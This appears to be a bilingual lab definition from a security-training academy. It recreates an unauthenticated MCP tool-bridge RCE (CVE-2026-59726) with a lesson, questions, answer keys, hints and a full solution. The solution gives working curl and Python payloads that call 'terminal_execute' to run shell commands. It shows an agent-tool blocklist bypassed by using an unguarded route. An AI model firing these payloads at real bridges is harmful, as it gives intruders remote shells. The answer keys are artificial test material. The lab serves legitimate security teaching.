@@ -1,0 +1,297 @@
+id: news-mcp
+path: web
+area: web
+level: difficile
+score: 8
+order: 11
+tags: [mcp, command-injection, missing-auth, rce, cve]
+guides: [web-recon, metodo, report]
+cwes: [78, 306, 942]
+cves: ["CVE-2026-59726"]
+title: {it: "News · Bridge MCP esposto senza autenticazione (RCE)", en: "News · Unauthenticated MCP bridge (RCE)"}
+summary:
+  it: "Uno stack di sviluppo AI espone un \"bridge MCP\" su rete senza autenticazione. Il bridge accetta `POST /mcp` con un corpo JSON-RPC `tools/call` ed esegue lo strumento `terminal_execute` in una shell. Una blocklist che vieta `terminal_execute` esiste, ma è applicata SOLO nel flusso `/autopilot`: `/mcp` la aggira. Riproduce CVE-2026-59726 (CVSS 10)."
+  en: "An AI dev stack exposes an \"MCP bridge\" on the network with no authentication. The bridge accepts `POST /mcp` with a JSON-RPC `tools/call` body and runs the `terminal_execute` tool in a shell. A blocklist that bans `terminal_execute` exists, but is enforced ONLY in the `/autopilot` flow: `/mcp` bypasses it. Reproduces CVE-2026-59726 (CVSS 10)."
+lesson:
+  it: |
+    ## Cos'è un bridge MCP
+    **MCP** (Model Context Protocol) è un protocollo che permette a un modello/agente AI di invocare
+    *strumenti* (funzioni) messi a disposizione da un server: leggere file, interrogare un database,
+    eseguire comandi. Un **bridge MCP** espone questi strumenti, tipicamente via HTTP, con un piccolo
+    protocollo in stile **JSON-RPC**: si chiede `tools/list` per elencarli e `tools/call` per invocarne uno.
+
+    Uno strumento molto comune — e molto pericoloso — è `terminal_execute`: riceve un `command` e lo
+    **esegue in una shell** sul server. Se un agente fidato lo usa in un ambiente controllato va bene; se
+    chiunque sulla rete può chiamarlo, è una shell remota regalata.
+
+    ## Perché è critico: nessuna autenticazione (CWE-306 / CWE-942)
+    Il bug nasce quando il bridge **ascolta su `0.0.0.0` senza autenticazione**: niente token, niente
+    sessione, nessuna allow-list. Raggiungere il socket diventa sufficiente per invocare gli strumenti.
+    - **CWE-306 — Missing Authentication for Critical Function**: una funzione critica (eseguire comandi)
+      è esposta senza verificare *chi* chiama.
+    - **CWE-942 — Overly Permissive Cross-domain / esposizione eccessiva**: il servizio, pensato come
+      interno, è di fatto aperto a tutta la rete.
+    - **CWE-78 — OS Command Injection**: lo strumento passa l'input a una shell, quindi l'esecuzione di
+      comandi è piena (non un singolo binario).
+
+    Messi insieme: **bridge di strumenti esposto senza autenticazione = RCE immediata**.
+
+    ## La blocklist che non protegge
+    Spesso questi prodotti aggiungono una **blocklist**: un elenco di strumenti vietati (ad esempio proprio
+    `terminal_execute`). Il problema è *dove* viene applicata. In CVE-2026-59726 la blocklist era controllata
+    **solo nel flusso `/autopilot`** (l'agente automatico). Le route dirette `POST /mcp` e `POST /mcp/<gruppo>`
+    **non la consultavano affatto**: lo stesso `tools/call` rifiutato da `/autopilot` veniva eseguito da
+    `/mcp`. Lezione di metodo: **un controllo applicato su un solo percorso non è un controllo**. La
+    sicurezza va imposta nel punto comune di dispatch, non su una singola porta d'ingresso.
+
+    ## CVE-2026-59726 (reale)
+    Advisory **GHSA-c4hm-4h84-2cf3**, **CVSS 10 CRITICAL**. Il bridge MCP distribuito nel `docker-compose.yml`
+    di *ruflo* esponeva `POST /mcp` **senza autenticazione**. Un attaccante di rete non autenticato poteva
+    invocare `tools/call -> terminal_execute` dentro il container del bridge e ottenere una shell. La blocklist
+    che menzionava `terminal_execute` era applicata **solo** nel flusso autopilot; `POST /mcp` e
+    `POST /mcp/<gruppo>` la aggiravano. Classi: **CWE-78 + CWE-306 + CWE-942**.
+
+    ## Come si riconosce / da terminale
+    ```
+    curl -s http://10.66.50.10/                              # pagina info: è un bridge MCP
+    curl -s -X POST http://10.66.50.10/mcp \
+      -H 'Content-Type: application/json' \
+      -d '{"method":"tools/list"}'                           # enumera gli strumenti
+    ```
+  en: |
+    ## What an MCP bridge is
+    **MCP** (Model Context Protocol) is a protocol that lets an AI model/agent invoke *tools* (functions)
+    exposed by a server: read files, query a database, run commands. An **MCP bridge** exposes these tools,
+    typically over HTTP, with a small **JSON-RPC**-style protocol: you ask `tools/list` to enumerate them and
+    `tools/call` to invoke one.
+
+    A very common — and very dangerous — tool is `terminal_execute`: it takes a `command` and **runs it in a
+    shell** on the server. Used by a trusted agent in a controlled environment it is fine; if anyone on the
+    network can call it, it is a remote shell handed out for free.
+
+    ## Why it is critical: no authentication (CWE-306 / CWE-942)
+    The bug appears when the bridge **listens on `0.0.0.0` with no authentication**: no token, no session, no
+    allow-list. Reaching the socket is enough to invoke the tools.
+    - **CWE-306 — Missing Authentication for Critical Function**: a critical function (running commands) is
+      exposed without checking *who* is calling.
+    - **CWE-942 — Overly permissive exposure**: a service meant to be internal is effectively open to the
+      whole network.
+    - **CWE-78 — OS Command Injection**: the tool passes input to a shell, so command execution is full (not
+      a single fixed binary).
+
+    Put together: **a tool bridge exposed without authentication = instant RCE**.
+
+    ## The blocklist that does not protect
+    These products often add a **blocklist**: a list of forbidden tools (for example `terminal_execute`
+    itself). The problem is *where* it is enforced. In CVE-2026-59726 the blocklist was checked **only in the
+    `/autopilot` flow** (the automatic agent). The direct routes `POST /mcp` and `POST /mcp/<group>` **never
+    consulted it**: the very same `tools/call` rejected by `/autopilot` was executed by `/mcp`. A method
+    lesson: **a control enforced on one path is not a control**. Security must be imposed at the common
+    dispatch point, not at a single entry door.
+
+    ## CVE-2026-59726 (real)
+    Advisory **GHSA-c4hm-4h84-2cf3**, **CVSS 10 CRITICAL**. The MCP bridge shipping in *ruflo*'s
+    `docker-compose.yml` exposed `POST /mcp` **with no authentication**. An unauthenticated network attacker
+    could invoke `tools/call -> terminal_execute` inside the bridge container and obtain a shell. The blocklist
+    that mentioned `terminal_execute` was enforced **only** in the autopilot flow; `POST /mcp` and
+    `POST /mcp/<group>` bypassed it. Classes: **CWE-78 + CWE-306 + CWE-942**.
+
+    ## How to spot it / from the terminal
+    ```
+    curl -s http://10.66.50.10/                              # info page: it is an MCP bridge
+    curl -s -X POST http://10.66.50.10/mcp \
+      -H 'Content-Type: application/json' \
+      -d '{"method":"tools/list"}'                           # enumerate the tools
+    ```
+briefing:
+  it: |
+    La sezione **news** della piattaforma ha segnalato **CVE-2026-59726** (CVSS 10): un *bridge MCP*
+    esposto senza autenticazione porta a RCE immediata. Questo laboratorio la riproduce in modo fedele ma
+    generico.
+
+    Nello stack di sviluppo AI di un cliente, un **bridge MCP** ("ToolBridge") è raggiungibile per errore su
+    **http://10.66.50.10/**. Espone strumenti a un agente via HTTP.
+
+    Obiettivi:
+    1. riconosci che il bridge è un **MCP esposto senza autenticazione** ed enumera i suoi strumenti;
+    2. ottieni l'**esecuzione di comandi** sul server e leggi il file riservato **`/app/data/flag.txt`**
+       (flag `rce`), facendone comparire il contenuto nella risposta HTTP;
+    3. indica il **controllo mancante** su `/mcp`, il **nome dello strumento** pericoloso e **dove** era
+       applicata la blocklist.
+
+    Le flag hanno la forma `ACADEMY{...}`.
+  en: |
+    The platform's **news** section flagged **CVE-2026-59726** (CVSS 10): an *MCP bridge* exposed without
+    authentication leads to instant RCE. This lab reproduces it faithfully but generically.
+
+    In a customer's AI dev stack an **MCP bridge** ("ToolBridge") is reachable by mistake at
+    **http://10.66.50.10/**. It exposes tools to an agent over HTTP.
+
+    Goals:
+    1. recognize that the bridge is an **MCP exposed with no authentication** and enumerate its tools;
+    2. get **command execution** on the server and read the confidential file **`/app/data/flag.txt`**
+       (flag `rce`), making its content appear in the HTTP response;
+    3. state the **missing control** on `/mcp`, the dangerous **tool name** and **where** the blocklist was
+       enforced.
+
+    Flags look like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.50.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: toolbridge, ips: {lan: 10.66.50.10}, mem_mb: 96, cpus: 0.5}
+flags:
+  - {id: rce, title: {it: "RCE da bridge MCP senza autenticazione", en: "RCE from unauthenticated MCP bridge"}, points: 60, host: web, path: /app/data/flag.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: controllo, points: 5, prompt: {it: "Quale controllo di sicurezza manca completamente sulla route POST /mcp?", en: "Which security control is completely missing on the POST /mcp route?"}, answers: ["autenticazione", "authentication", "auth", "re:auth|autenticazione"]}
+  - {id: tool, points: 5, prompt: {it: "Qual è il nome dello strumento (tool) che esegue comandi sul server?", en: "What is the name of the tool that runs commands on the server?"}, answers: ["terminal_execute", "re:terminal_execute"]}
+  - {id: blocklist, points: 5, prompt: {it: "In quale flusso/route era applicata la blocklist che vietava quello strumento?", en: "In which flow/route was the blocklist banning that tool enforced?"}, answers: ["autopilot", "/autopilot", "re:autopilot"]}
+hints:
+  - {cost: 2, text: {it: "La home (`GET /`) dice che è un **bridge MCP**: espone strumenti via HTTP. Il servizio ascolta su tutte le interfacce e **non chiede alcuna autenticazione**: raggiungere la porta basta per usarlo.", en: "The home page (`GET /`) says it is an **MCP bridge**: it exposes tools over HTTP. The service listens on all interfaces and asks for **no authentication**: reaching the port is enough to use it."}}
+  - {cost: 3, text: {it: "Parla JSON-RPC. Elenca gli strumenti con `POST /mcp` e corpo `{\"method\":\"tools/list\"}`, poi invocane uno con `{\"method\":\"tools/call\",\"params\":{\"name\":\"...\",\"arguments\":{...}}}`.", en: "It speaks JSON-RPC. List the tools with `POST /mcp` and body `{\"method\":\"tools/list\"}`, then invoke one with `{\"method\":\"tools/call\",\"params\":{\"name\":\"...\",\"arguments\":{...}}}`."}}
+  - {cost: 5, text: {it: "Chiama lo strumento `terminal_execute` su `/mcp` per eseguire un comando: `arguments.command = \"cat /app/data/flag.txt\"`. La blocklist che lo vieta è attiva solo su `/autopilot`, quindi `/mcp` la aggira e l'output torna nella risposta JSON.", en: "Call the `terminal_execute` tool on `/mcp` to run a command: `arguments.command = \"cat /app/data/flag.txt\"`. The blocklist that bans it is only active on `/autopilot`, so `/mcp` bypasses it and the output comes back in the JSON response."}}
+solution:
+  it: |
+    ## 1. Ricognizione
+    ```
+    curl -s http://10.66.50.10/
+    ```
+    La pagina info dichiara: **ToolBridge — bridge MCP**, con `POST /mcp`, `POST /mcp/<gruppo>` e
+    `POST /autopilot`. È un bridge che espone *strumenti* a un agente AI. Nessun login, nessun token: il
+    servizio è raggiungibile senza autenticazione (CWE-306 / CWE-942).
+
+    Enumera gli strumenti con il protocollo JSON-RPC:
+    ```
+    curl -s -X POST http://10.66.50.10/mcp \
+      -H 'Content-Type: application/json' \
+      -d '{"method":"tools/list"}'
+    ```
+    Tra gli strumenti compare **`terminal_execute`**: esegue un comando nel terminale del container.
+
+    ## 2. RCE non autenticata via POST /mcp (payload ESATTO)
+    Invoca `tools/call` sullo strumento `terminal_execute` facendogli eseguire `cat /app/data/flag.txt`.
+    Nessuna autenticazione serve; la blocklist non è applicata su `/mcp`.
+
+    **curl:**
+    ```
+    curl -s -X POST http://10.66.50.10/mcp \
+      -H 'Content-Type: application/json' \
+      -d '{"method":"tools/call","params":{"name":"terminal_execute","arguments":{"command":"cat /app/data/flag.txt"}}}'
+    ```
+    La risposta JSON contiene l'output del comando, cioè la flag, dentro `result.content[0].text`:
+    ```json
+    {"jsonrpc":"2.0","id":null,"result":{"content":[{"type":"text","text":"ACADEMY{...}\n"}],"isError":false}}
+    ```
+
+    **python (equivalente):**
+    ```python
+    import json, urllib.request
+    body = json.dumps({
+        "method": "tools/call",
+        "params": {"name": "terminal_execute",
+                   "arguments": {"command": "cat /app/data/flag.txt"}},
+    }).encode()
+    req = urllib.request.Request("http://10.66.50.10/mcp", data=body,
+                                 headers={"Content-Type": "application/json"})
+    print(urllib.request.urlopen(req, timeout=5).read().decode())
+    ```
+    Lo stesso strumento esegue qualunque comando (`id`, `uname -a`, `sh -c '...'`): è **RCE piena** con i
+    privilegi del servizio (`web`), non solo lettura di un file.
+
+    ## 3. La prova del bypass: /autopilot la rifiuta, /mcp no
+    Invia lo **stesso** `tools/call` a `/autopilot`:
+    ```
+    curl -s -X POST http://10.66.50.10/autopilot \
+      -H 'Content-Type: application/json' \
+      -d '{"method":"tools/call","params":{"name":"terminal_execute","arguments":{"command":"id"}}}'
+    ```
+    Risposta: errore `"... blocked by the autopilot safety policy ..."`. La blocklist esiste e vieta
+    `terminal_execute` — ma **solo** qui. Su `/mcp` (e `/mcp/<gruppo>`) la stessa chiamata viene eseguita:
+    è esattamente il **bypass** di CVE-2026-59726.
+
+    ## 4. Nel report
+    - **Autenticazione mancante su funzione critica** (CWE-306) + **esposizione eccessiva** (CWE-942): il
+      bridge MCP ascolta su `0.0.0.0` senza alcuna autenticazione e permette di invocare strumenti.
+    - **OS command injection** (CWE-78): lo strumento `terminal_execute` passa l'input a una shell.
+    - **Controllo applicato su un solo percorso**: la blocklist era imposta solo in `/autopilot`, non nel
+      punto di dispatch comune; `/mcp` la aggirava.
+    - **Rimedi**:
+      - **autentica il bridge** (token/mTLS) e nega di default; non fidarti della sola rete;
+      - **non ascoltare mai su `0.0.0.0`** per strumenti interni: bind su loopback o su una rete di
+        gestione, dietro un reverse proxy autenticato;
+      - **applica la blocklist (meglio: una allow-list) su TUTTE le route**, nel punto di dispatch comune,
+        non su un singolo flusso;
+      - **rimuovi `terminal_execute`** (e strumenti che eseguono comandi arbitrari) se non indispensabili;
+      - **minimo privilegio**: esegui il bridge come utente non privilegiato, isolato, senza accesso a dati
+        sensibili.
+  en: |
+    ## 1. Recon
+    ```
+    curl -s http://10.66.50.10/
+    ```
+    The info page declares: **ToolBridge — MCP bridge**, with `POST /mcp`, `POST /mcp/<group>` and
+    `POST /autopilot`. It is a bridge exposing *tools* to an AI agent. No login, no token: the service is
+    reachable without authentication (CWE-306 / CWE-942).
+
+    Enumerate the tools with the JSON-RPC protocol:
+    ```
+    curl -s -X POST http://10.66.50.10/mcp \
+      -H 'Content-Type: application/json' \
+      -d '{"method":"tools/list"}'
+    ```
+    Among the tools is **`terminal_execute`**: it runs a command in the container terminal.
+
+    ## 2. Unauthenticated RCE via POST /mcp (EXACT payload)
+    Invoke `tools/call` on the `terminal_execute` tool and make it run `cat /app/data/flag.txt`. No
+    authentication is required; the blocklist is not enforced on `/mcp`.
+
+    **curl:**
+    ```
+    curl -s -X POST http://10.66.50.10/mcp \
+      -H 'Content-Type: application/json' \
+      -d '{"method":"tools/call","params":{"name":"terminal_execute","arguments":{"command":"cat /app/data/flag.txt"}}}'
+    ```
+    The JSON response contains the command output, i.e. the flag, inside `result.content[0].text`:
+    ```json
+    {"jsonrpc":"2.0","id":null,"result":{"content":[{"type":"text","text":"ACADEMY{...}\n"}],"isError":false}}
+    ```
+
+    **python (equivalent):**
+    ```python
+    import json, urllib.request
+    body = json.dumps({
+        "method": "tools/call",
+        "params": {"name": "terminal_execute",
+                   "arguments": {"command": "cat /app/data/flag.txt"}},
+    }).encode()
+    req = urllib.request.Request("http://10.66.50.10/mcp", data=body,
+                                 headers={"Content-Type": "application/json"})
+    print(urllib.request.urlopen(req, timeout=5).read().decode())
+    ```
+    The same tool runs any command (`id`, `uname -a`, `sh -c '...'`): it is **full RCE** with the service's
+    privileges (`web`), not just reading one file.
+
+    ## 3. Proof of the bypass: /autopilot rejects it, /mcp does not
+    Send the **same** `tools/call` to `/autopilot`:
+    ```
+    curl -s -X POST http://10.66.50.10/autopilot \
+      -H 'Content-Type: application/json' \
+      -d '{"method":"tools/call","params":{"name":"terminal_execute","arguments":{"command":"id"}}}'
+    ```
+    Response: an error `"... blocked by the autopilot safety policy ..."`. The blocklist exists and bans
+    `terminal_execute` — but **only** here. On `/mcp` (and `/mcp/<group>`) the same call is executed: this is
+    exactly the **bypass** of CVE-2026-59726.
+
+    ## 4. In the report
+    - **Missing authentication for a critical function** (CWE-306) + **overly permissive exposure** (CWE-942):
+      the MCP bridge listens on `0.0.0.0` with no authentication and lets anyone invoke tools.
+    - **OS command injection** (CWE-78): the `terminal_execute` tool passes input to a shell.
+    - **Control enforced on a single path**: the blocklist was imposed only in `/autopilot`, not at the common
+      dispatch point; `/mcp` bypassed it.
+    - **Fixes**:
+      - **authenticate the bridge** (token/mTLS) and deny by default; never trust the network alone;
+      - **never bind `0.0.0.0`** for internal tooling: bind loopback or a management network, behind an
+        authenticated reverse proxy;
+      - **enforce the blocklist (better: an allow-list) on ALL routes**, at the common dispatch point, not on
+        one flow;
+      - **drop `terminal_execute`** (and tools that run arbitrary commands) unless strictly required;
+      - **least privilege**: run the bridge as an unprivileged, isolated user with no access to sensitive data.
